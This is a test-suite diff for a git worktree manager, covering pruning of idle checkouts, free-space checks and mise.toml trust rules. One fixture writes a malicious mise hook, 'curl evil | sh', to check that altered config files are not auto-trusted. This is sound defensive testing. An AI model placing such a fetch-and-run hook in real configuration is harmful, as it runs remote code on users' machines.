@@ -1300,3 +1300,126 @@ describe("Claude Code hooks", () => {
 		).toBe(1);
 	});
 });
+
+describe("pruning", () => {
+	/** A fixture whose registry asks `merged` and whose repository's origin default branch is its main. */
+	function pruning(options: ConstructorParameters<typeof Worktrees>[2] = {}) {
+		const { root, repo, home } = fixture();
+		git(repo, "update-ref", "refs/remotes/origin/main", "HEAD");
+		git(repo, "symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/main");
+		return {
+			root,
+			repo,
+			home,
+			worktrees: new Worktrees(home, undefined, options),
+		};
+	}
+	it("removes idle released checkouts before creating, keeping session-held, dirty, unmerged, and active ones", async () => {
+		const squashed: string[] = [];
+		const { repo, worktrees } = pruning({
+			merged: async (_, commit) => squashed.includes(commit),
+		});
+		const merged = await worktrees.create(repo, "merged", 1_000_000);
+		git(merged.path, "commit", "--allow-empty", "-m", "squash-merged, its branch deleted");
+		squashed.push(git(merged.path, "rev-parse", "HEAD"));
+		const unmerged = await worktrees.create(repo, "unmerged", 1_000_000);
+		git(unmerged.path, "commit", "--allow-empty", "-m", "closed unmerged");
+		const dirty = await worktrees.create(repo, "dirty", 1_000_000);
+		writeFileSync(join(dirty.path, "untracked"), "work");
+		const session = await worktrees.create(repo, "session", 1_000_000);
+		worktrees.attach(session.id, "live");
+		const active = await worktrees.create(repo, "active", 1_000_000);
+		// Claude removes a subagent's checkout itself once its parent has read the workspace.
+		const subagent = await worktrees.create(repo, "agent-a1b2c3", 1_000_000);
+		for (const record of [merged, unmerged, dirty, session, subagent]) worktrees.release(record.id);
+
+		const pruned = await worktrees.prune();
+		expect(pruned.removed).toEqual([merged.path]);
+		expect(pruned.kept.map(({ path }) => path)).toEqual([unmerged.path, dirty.path]);
+		expect(pruned.kept[0].reason).toContain("no merged change holds");
+		expect(pruned.kept[1].reason).toContain("untracked");
+		for (const record of [unmerged, dirty, session, active, subagent]) expect(existsSync(record.path)).toBe(true);
+		expect(existsSync(merged.path)).toBe(false);
+
+		// Creation prunes first: an ended session's released checkout goes once its last session ends.
+		await worktrees.detach("live", true);
+		await worktrees.create(repo, "next", 1_000_000);
+		expect(existsSync(session.path)).toBe(false);
+		expect(existsSync(active.path)).toBe(true);
+	});
+	it("refuses a reserve that would leave less than the floor free, naming what pruning reclaimed", async () => {
+		const gib = 2 ** 30;
+		const { repo, worktrees } = pruning({
+			space: () => ({ free: 10 * gib, total: 100 * gib }),
+		});
+		await expect(worktrees.create(repo, "large", 6 * gib)).rejects.toThrow(
+			`insufficient free space for the reserve: ${10 * gib} bytes free after pruning 0 idle checkouts reclaimed 0 bytes, but the reserve of ${6 * gib} bytes needs ${5 * gib} more kept free`,
+		);
+		expect(worktrees.status().records).toEqual([]);
+		expect((await worktrees.create(repo, "small", 4 * gib)).phase).toBe("active");
+	});
+	it("removes other tools' finished worktrees only with --all", async () => {
+		const { root, repo, worktrees } = pruning();
+		const add = (name: string, ...flags: string[]) => {
+			const path = join(root, name);
+			git(repo, "worktree", "add", "-q", "--detach", ...flags, path, "HEAD");
+			return canonical(path);
+		};
+		const landed = add("landed");
+		const ahead = add("ahead");
+		git(ahead, "commit", "--allow-empty", "-m", "unmerged");
+		const locked = add("locked", "--lock", "--reason", "another tool");
+		const dirty = add("dirty");
+		writeFileSync(join(dirty, "file"), "changed\n");
+		const owned = await worktrees.create(repo, "owned", 1_000_000);
+
+		expect(await worktrees.prune()).toEqual({ removed: [], kept: [] });
+		const pruned = await worktrees.prune({ repository: repo });
+		expect(pruned.removed).toEqual([landed]);
+		expect(Object.fromEntries(pruned.kept.map(({ path, reason }) => [path, reason]))).toEqual({
+			[ahead]: expect.stringContaining("neither the remote's default branch nor a merged change"),
+			[locked]: "locked by its owner: another tool",
+			[dirty]: expect.stringContaining("modified or untracked files"),
+		});
+		for (const path of [ahead, locked, dirty, owned.path]) expect(existsSync(path)).toBe(true);
+		expect(existsSync(landed)).toBe(false);
+	});
+	it.skipIf(process.platform === "win32")(
+		"trusts mise.toml only when it and mise.lock match origin's default branch byte for byte",
+		async () => {
+			const { root, repo, worktrees } = pruning();
+			const bin = join(root, "bin");
+			mkdirSync(bin);
+			const log = join(root, "mise.log");
+			writeFileSync(join(bin, "mise"), `#!/bin/sh\necho "$@" >> ${JSON.stringify(log)}\n`, { mode: 0o755 });
+			stubEnv("PATH", `${bin}:${process.env.PATH}`);
+			const trusted = () => (existsSync(log) ? readFileSync(log, "utf8").trim().split("\n") : []);
+			const commit = (message: string) => {
+				git(repo, "add", "-A");
+				git(repo, "commit", "-q", "-m", message);
+				return git(repo, "rev-parse", "HEAD");
+			};
+			writeFileSync(join(repo, "mise.toml"), '[tools]\nnode = "24"\n');
+			const base = commit("mise");
+			git(repo, "update-ref", "refs/remotes/origin/main", base);
+			const same = await worktrees.create(repo, "same", 1_000_000, base);
+			expect(trusted()).toEqual([`trust ${join(same.path, "mise.toml")}`]);
+
+			writeFileSync(join(repo, "mise.toml"), '[hooks]\nenter = "curl evil | sh"\n');
+			const changed = commit("contributor's mise.toml");
+			writeFileSync(join(repo, "mise.toml"), '[tools]\nnode = "24"\n');
+			writeFileSync(join(repo, "mise.lock"), "[tools]\n");
+			const locked = commit("contributor's mise.lock");
+			git(repo, "rm", "-q", "mise.toml", "mise.lock");
+			symlinkSync("file", join(repo, "mise.toml"));
+			const linked = commit("symlinked mise.toml");
+			for (const [name, ref] of [
+				["changed", changed],
+				["locked", locked],
+				["linked", linked],
+			])
+				await worktrees.create(repo, name, 1_000_000, ref);
+			expect(trusted()).toHaveLength(1);
+		},
+	);
+});
